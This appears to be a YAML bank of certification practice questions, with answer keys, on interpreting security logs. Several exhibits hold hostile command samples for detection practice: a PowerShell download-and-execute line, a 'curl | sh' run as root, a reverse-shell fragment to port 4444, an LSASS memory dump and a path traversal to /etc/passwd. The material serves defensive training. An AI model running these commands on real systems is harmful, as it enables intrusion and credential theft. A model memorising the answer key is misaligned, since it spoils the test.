@@ -1,0 +1,536 @@
+certification: ccnacbr-200-201-v1.2
+topic: '3.5'
+questions:
+- id: ccnacbr-200-201-v1.2-3.5-q0001
+  difficulty: easy
+  type: single
+  question: Which Windows Security event ID records a failed logon?
+  choices:
+  - id: A
+    text: '4625'
+    explanation: Correct. 4625 is "An account failed to log on".
+  - id: B
+    text: '4624'
+    explanation: Incorrect. Successful logon.
+  - id: C
+    text: '4634'
+    explanation: Incorrect. Logoff.
+  - id: D
+    text: '4720'
+    explanation: Incorrect. User account created.
+  answer:
+  - A
+  explanation: Many 4625 events can indicate brute force or password spraying.
+  references: &id001
+  - https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4625
+  - https://csrc.nist.gov/pubs/sp/800/92/final
+  - https://man7.org/linux/man-pages/man8/sshd.8.html
+  source: original
+- id: ccnacbr-200-201-v1.2-3.5-q0002
+  difficulty: easy
+  type: single
+  question: Which Windows Security event ID records a successful logon?
+  choices:
+  - id: A
+    text: '4625'
+    explanation: Incorrect. Failed logon.
+  - id: B
+    text: '4648'
+    explanation: Incorrect. Logon with explicit credentials.
+  - id: C
+    text: '1102'
+    explanation: Incorrect. Audit log cleared.
+  - id: D
+    text: '4624'
+    explanation: Correct. 4624 records successful logons with logon type.
+  answer:
+  - D
+  explanation: Logon type 10 means RemoteInteractive (RDP); type 3 means network.
+  references:
+  - https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4624
+  - https://csrc.nist.gov/pubs/sp/800/92/final
+  source: original
+- id: ccnacbr-200-201-v1.2-3.5-q0003
+  difficulty: easy
+  type: single
+  question: Which Linux log file records SSH authentication on Debian or Ubuntu systems?
+  choices:
+  - id: A
+    text: /var/log/dpkg.log
+    explanation: Incorrect. Package installs.
+  - id: B
+    text: /etc/ssh/sshd_config
+    explanation: Incorrect. Configuration file, not a log.
+  - id: C
+    text: /var/log/auth.log
+    explanation: Correct. sshd writes authentication messages there.
+  - id: D
+    text: /var/log/boot.log
+    explanation: Incorrect. Boot messages.
+  answer:
+  - C
+  explanation: Red Hat-based systems use /var/log/secure.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-3.5-q0004
+  difficulty: easy
+  type: single
+  question: What does a SIEM primarily do with logs?
+  choices:
+  - id: A
+    text: Blocks malicious traffic inline at the network perimeter based on signatures in packets
+    explanation: Incorrect. That is IPS.
+  - id: B
+    text: Collects, normalizes, correlates and alerts on events from many sources
+    explanation: Correct. SIEMs centralize analysis.
+  - id: C
+    text: Deletes old logs to save space without retaining them
+    explanation: Incorrect. Not its purpose.
+  - id: D
+    text: Encrypts endpoints
+    explanation: Incorrect. Not its purpose.
+  answer:
+  - B
+  explanation: Correlation rules turn separate events into incidents.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-3.5-q0005
+  difficulty: easy
+  type: single
+  question: What does a SOAR platform add to log-based detection?
+  choices:
+  - id: A
+    text: A new type of operating system log format that replaces Windows events and syslog everywhere
+    explanation: Incorrect. Not a log format.
+  - id: B
+    text: Automated playbooks for enrichment and response
+    explanation: Correct. SOAR orchestrates actions.
+  - id: C
+    text: Packet capture storage
+    explanation: Incorrect. Not its main role.
+  - id: D
+    text: Antivirus signatures
+    explanation: Incorrect. Not its role.
+  answer:
+  - B
+  explanation: SOAR logs record which actions ran and their results.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-3.5-q0006
+  difficulty: easy
+  type: single
+  question: Which Windows event ID indicates the Security audit log was cleared?
+  choices:
+  - id: A
+    text: '1102'
+    explanation: Correct. The audit log was cleared.
+  - id: B
+    text: '4688'
+    explanation: Incorrect. Process created.
+  - id: C
+    text: '7045'
+    explanation: Incorrect. Service installed.
+  - id: D
+    text: '4740'
+    explanation: Incorrect. Account locked out.
+  answer:
+  - A
+  explanation: Log clearing is a strong anti-forensics indicator.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-3.5-q0007
+  difficulty: medium
+  type: scenario
+  question: Review the exhibit (Windows Security log). What is the most likely activity?
+  exhibit: |
+    4625 Account: admin  Source: 203.0.113.17  LogonType: 10  Failure: 0xC000006A (bad password) x 1,240 in 15 min
+    4625 Account: administrator  Source: 203.0.113.17  x 980
+    4624 Account: helpdesk  Source: 203.0.113.17  LogonType: 10  at 03:41
+  choices:
+  - id: A
+    text: Normal users mistyping passwords during the morning login rush before the help desk opens
+    explanation: Incorrect. One external source with thousands of failures.
+  - id: B
+    text: A Kerberos ticket renewal
+    explanation: Incorrect. Not shown.
+  - id: C
+    text: A service account password rotation
+    explanation: Incorrect. Not shown.
+  - id: D
+    text: An RDP brute-force attack that succeeded on helpdesk
+    explanation: Correct. Many failures from one source and then a type 10 success.
+  answer:
+  - D
+  explanation: Correlate with RDP exposure and lock down the account.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-3.5-q0008
+  difficulty: medium
+  type: scenario
+  question: Review the exhibit (Linux auth.log). What happened?
+  exhibit: |
+    Dec 03 01:12:44 web01 sshd[2211]: Failed password for invalid user oracle from 198.51.100.23 port 51144 ssh2
+    Dec 03 01:12:46 web01 sshd[2213]: Failed password for invalid user test from 198.51.100.23 port 51150 ssh2
+    Dec 03 01:13:02 web01 sshd[2240]: Accepted publickey for deploy from 10.0.5.9 port 40022 ssh2
+  choices:
+  - id: A
+    text: The attacker from 198.51.100.23 logged in as deploy using a stolen public key file from the server
+    explanation: Incorrect. The success came from 10.0.5.9.
+  - id: B
+    text: The server's SSH service crashed
+    explanation: Incorrect. No crash shown.
+  - id: C
+    text: External username guessing failed; an internal key-based login for deploy succeeded
+    explanation: Correct. Invalid users failed; the success came from an internal key.
+  - id: D
+    text: A sudo privilege escalation occurred
+    explanation: Incorrect. No sudo events shown.
+  answer:
+  - C
+  explanation: Reading source IPs and methods prevents misattributing events.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-3.5-q0009
+  difficulty: medium
+  type: multiple
+  question: Which two Windows events help detect persistence through new services or scheduled tasks? (Choose two.)
+  choices:
+  - id: A
+    text: 7045 (System log, service installed)
+    explanation: Correct. New services are logged.
+  - id: B
+    text: 4634 (logoff)
+    explanation: Incorrect. Not persistence.
+  - id: C
+    text: 4698 (scheduled task created)
+    explanation: Correct. New tasks are logged.
+  - id: D
+    text: 5156 (connection allowed by WFP)
+    explanation: Incorrect. Network event.
+  - id: E
+    text: 4647 (user-initiated logoff)
+    explanation: Incorrect. Not persistence.
+  answer:
+  - A
+  - C
+  explanation: Alert on unusual service or task creation.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-3.5-q0010
+  difficulty: medium
+  type: scenario
+  question: Review the exhibit (web server access log). What event does it show?
+  exhibit: |
+    198.51.100.77 - - [03/Dec/2026:10:12:01 +0000] "GET /admin/../../../../etc/passwd HTTP/1.1" 200 1876 "-" "Mozilla/5.0"
+  choices:
+  - id: A
+    text: A normal administrator browsing the admin console from the office network through the proxy
+    explanation: Incorrect. The path escapes the web root.
+  - id: B
+    text: A SQL injection attempt
+    explanation: Incorrect. No SQL syntax.
+  - id: C
+    text: A path traversal attempt that returned 1,876 bytes with HTTP 200, likely successful
+    explanation: Correct. The 200 status and size suggest the file was served.
+  - id: D
+    text: A failed request blocked by the WAF
+    explanation: Incorrect. Status 200 indicates success.
+  answer:
+  - C
+  explanation: Application logs show the request and outcome.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-3.5-q0011
+  difficulty: medium
+  type: single
+  question: Which command-line log entry suggests an attempt to download and execute code?
+  choices:
+  - id: A
+    text: ipconfig /all, which displays the network configuration of the workstation to the user
+    explanation: Incorrect. Benign.
+  - id: B
+    text: powershell -c "IEX(New-Object Net.WebClient).DownloadString('http://198.51.100.9/a.ps1')"
+    explanation: Correct. It downloads and runs code in memory.
+  - id: C
+    text: dir C:\Users
+    explanation: Incorrect. Benign listing.
+  - id: D
+    text: whoami
+    explanation: Incorrect. Discovery, but not download.
+  answer:
+  - B
+  explanation: Command-line logging (4688 or Sysmon 1) captures such activity.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-3.5-q0012
+  difficulty: medium
+  type: scenario
+  question: Review the exhibit (SIEM correlation). What should the analyst conclude?
+  exhibit: |
+    Rule: "Impossible travel" fired for user mfaria
+    08:02 Login VPN from Lisbon (93.x) success
+    08:19 Login M365 from Singapore (203.0.113.5) success, new device, legacy auth
+  choices:
+  - id: A
+    text: Likely account compromise via a non-MFA legacy protocol from Singapore
+    explanation: Correct. Distance and legacy auth suggest stolen credentials.
+  - id: B
+    text: Normal travel because flights from Lisbon to Singapore take less than twenty minutes on business routes
+    explanation: Incorrect. Physically impossible.
+  - id: C
+    text: A SIEM time zone error
+    explanation: Incorrect. Possible, but the new device and legacy auth point to compromise.
+  - id: D
+    text: A VPN misconfiguration
+    explanation: Incorrect. Not supported.
+  answer:
+  - A
+  explanation: Verify, revoke sessions and block legacy authentication.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-3.5-q0013
+  difficulty: medium
+  type: single
+  question: Which Linux command shows recent successful logins from the wtmp file?
+  choices:
+  - id: A
+    text: lastb, which lists only successful logins recorded in the btmp file
+    explanation: Incorrect. lastb lists failed logins.
+  - id: B
+    text: uptime
+    explanation: Incorrect. Shows load and uptime.
+  - id: C
+    text: free
+    explanation: Incorrect. Shows memory.
+  - id: D
+    text: last
+    explanation: Correct. last reads /var/log/wtmp.
+  answer:
+  - D
+  explanation: Comparing last and lastb helps assess brute-force success.
+  references:
+  - https://man7.org/linux/man-pages/man1/last.1.html
+  - https://csrc.nist.gov/pubs/sp/800/92/final
+  source: original
+- id: ccnacbr-200-201-v1.2-3.5-q0014
+  difficulty: medium
+  type: scenario
+  question: Review the exhibit (SOAR playbook log). What happened?
+  exhibit: |
+    10:01 Trigger: EDR alert "Ransomware behavior" host FIN-PC-07
+    10:01 Enrich: user = jkowal, asset criticality = medium
+    10:02 Action: isolate host FIN-PC-07 -> SUCCESS
+    10:02 Action: disable AD account jkowal -> FAILED (insufficient permissions)
+    10:03 Notify: SOC queue ticket #4471
+  choices:
+  - id: A
+    text: The playbook fully contained the incident, so analysts need take no further action at all
+    explanation: Incorrect. One step failed.
+  - id: B
+    text: The EDR alert was a false positive
+    explanation: Incorrect. Not determined.
+  - id: C
+    text: The ticket was closed automatically
+    explanation: Incorrect. It was created.
+  - id: D
+    text: The host was isolated, but the account was not disabled and needs manual action
+    explanation: Correct. The disable step failed.
+  answer:
+  - D
+  explanation: SOAR logs show exactly which response steps succeeded.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-3.5-q0015
+  difficulty: medium
+  type: single
+  question: Which Windows event pair shows a user being added to a privileged group?
+  choices:
+  - id: A
+    text: 4624 followed by 4634, which show the user logging on and off the domain controller
+    explanation: Incorrect. Logon/logoff.
+  - id: B
+    text: 4625 followed by 4740
+    explanation: Incorrect. Failed logon and lockout.
+  - id: C
+    text: 4728 or 4732 (member added to a security group)
+    explanation: Correct. These record membership changes.
+  - id: D
+    text: 1102 followed by 4688
+    explanation: Incorrect. Log clear and process creation.
+  answer:
+  - C
+  explanation: Changes to Domain Admins or local Administrators deserve alerts.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-3.5-q0016
+  difficulty: medium
+  type: single
+  question: Which syslog severity level indicates an emergency where the system is unusable?
+  choices:
+  - id: A
+    text: 7 (debug), which is used for the most critical failures on network devices
+    explanation: Incorrect. 7 is the least severe.
+  - id: B
+    text: 0 (emergency)
+    explanation: Correct. Syslog severity 0 is the most severe.
+  - id: C
+    text: 4 (warning)
+    explanation: Incorrect. Mid-level.
+  - id: D
+    text: 6 (informational)
+    explanation: Incorrect. Low severity.
+  answer:
+  - B
+  explanation: Severity filtering affects which events reach the SIEM.
+  references:
+  - https://www.rfc-editor.org/rfc/rfc5424
+  - https://csrc.nist.gov/pubs/sp/800/92/final
+  source: original
+- id: ccnacbr-200-201-v1.2-3.5-q0017
+  difficulty: hard
+  type: scenario
+  question: Review the exhibit (Sysmon). What event is occurring?
+  exhibit: |
+    Event 1: Image C:\Windows\System32\rundll32.exe  CommandLine: rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 712 C:\Temp\d.bin full
+    ParentImage: C:\Windows\System32\cmd.exe   User: CORP\svc_web
+    Event 10: TargetImage C:\Windows\System32\lsass.exe (PID 712) GrantedAccess 0x1FFFFF
+  choices:
+  - id: A
+    text: LSASS memory dumping with comsvcs.dll for credential theft
+    explanation: Correct. MiniDump of PID 712 (lsass) is a known technique.
+  - id: B
+    text: A normal crash dump created by Windows Error Reporting for a failed web application process
+    explanation: Incorrect. It targets lsass with a LOLBin.
+  - id: C
+    text: A legitimate backup of system files
+    explanation: Incorrect. Not backup behavior.
+  - id: D
+    text: A software update installing a DLL
+    explanation: Incorrect. No installation shown.
+  answer:
+  - A
+  explanation: Credential theft should trigger containment and password resets.
+  references:
+  - https://attack.mitre.org/techniques/T1003/001/
+  - https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon
+  source: original
+- id: ccnacbr-200-201-v1.2-3.5-q0018
+  difficulty: hard
+  type: scenario
+  question: Review the exhibit (Linux). Which conclusion is best supported?
+  exhibit: |
+    Dec 04 02:01:10 db01 sudo: www-data : TTY=unknown ; PWD=/var/www ; USER=root ; COMMAND=/bin/bash -c "curl -s http://203.0.113.8/x | sh"
+    Dec 04 02:01:12 db01 CRON[3311]: (root) CMD (/tmp/.k/run >/dev/null 2>&1)
+  choices:
+  - id: A
+    text: The web server account ran a remote script as root, and a cron job runs from /tmp
+    explanation: Correct. Privilege abuse and persistence are evident.
+  - id: B
+    text: Routine package maintenance by the database administrator using the approved deployment pipeline
+    explanation: Incorrect. www-data executing curl | sh is not routine.
+  - id: C
+    text: A failed sudo attempt
+    explanation: Incorrect. The command ran as root.
+  - id: D
+    text: A normal logrotate job
+    explanation: Incorrect. The path and command are suspicious.
+  answer:
+  - A
+  explanation: Review sudoers rules that allow www-data and remove the persistence.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-3.5-q0019
+  difficulty: hard
+  type: multiple
+  question: Which two log sources together best confirm that a phishing attachment executed on a host? (Choose two.)
+  choices:
+  - id: A
+    text: DHCP logs for the host
+    explanation: Incorrect. Address mapping only.
+  - id: B
+    text: E-mail gateway logs showing delivery of the attachment
+    explanation: Correct. Delivery evidence.
+  - id: C
+    text: Printer logs
+    explanation: Incorrect. Unrelated.
+  - id: D
+    text: EDR or Sysmon process creation showing the attachment's process launching
+    explanation: Correct. Execution evidence.
+  - id: E
+    text: Spanning-tree logs
+    explanation: Incorrect. Unrelated.
+  answer:
+  - B
+  - D
+  explanation: Delivery plus execution establish the chain.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-3.5-q0020
+  difficulty: hard
+  type: single
+  question: A SIEM shows 4625 failures for 300 different accounts, each failing once or twice from the same IP within 10 minutes.
+    What attack is this?
+  choices:
+  - id: A
+    text: A classic brute-force attack against a single account using thousands of passwords per minute
+    explanation: Incorrect. That targets one account.
+  - id: B
+    text: A Kerberoasting attack
+    explanation: Incorrect. That requests service tickets.
+  - id: C
+    text: A pass-the-hash attack
+    explanation: Incorrect. Would show successful NTLM logons.
+  - id: D
+    text: Password spraying
+    explanation: Correct. Few attempts per account across many accounts avoids lockout.
+  answer:
+  - D
+  explanation: Detect spraying by counting distinct accounts per source.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-3.5-q0021
+  difficulty: hard
+  type: scenario
+  question: Review the exhibit (Windows PowerShell Operational log). What does it show?
+  exhibit: |
+    Event 4104 ScriptBlockText: $c=New-Object Net.Sockets.TCPClient('198.51.100.40',4444);$s=$c.GetStream();...iex $d...
+  choices:
+  - id: A
+    text: A benign PowerShell module that downloads help files from Microsoft's documentation site
+    explanation: Incorrect. It connects to an IP on 4444 and executes input.
+  - id: B
+    text: A scheduled task creation
+    explanation: Incorrect. Not shown.
+  - id: C
+    text: A reverse shell connecting to 198.51.100.40 on TCP 4444
+    explanation: Correct. The script opens a socket and executes received commands.
+  - id: D
+    text: A DNS lookup
+    explanation: Incorrect. Not shown.
+  answer:
+  - C
+  explanation: Script block logging exposes decoded PowerShell payloads.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-3.5-q0022
+  difficulty: hard
+  type: single
+  question: Which statement about interpreting logs from different time zones in a SIEM is correct?
+  choices:
+  - id: A
+    text: SIEMs always correct time zones automatically, so analysts never need to check timestamps
+    explanation: Incorrect. Parsing errors happen.
+  - id: B
+    text: Normalize to UTC and verify each source's offset before building timelines
+    explanation: Correct. Mismatched offsets reorder events.
+  - id: C
+    text: Local time is always better than UTC for investigations across sites
+    explanation: Incorrect. UTC avoids ambiguity.
+  - id: D
+    text: Time zones do not affect correlation
+    explanation: Incorrect. They do.
+  answer:
+  - B
+  explanation: Accurate timelines depend on time normalization.
+  references: *id001
+  source: original
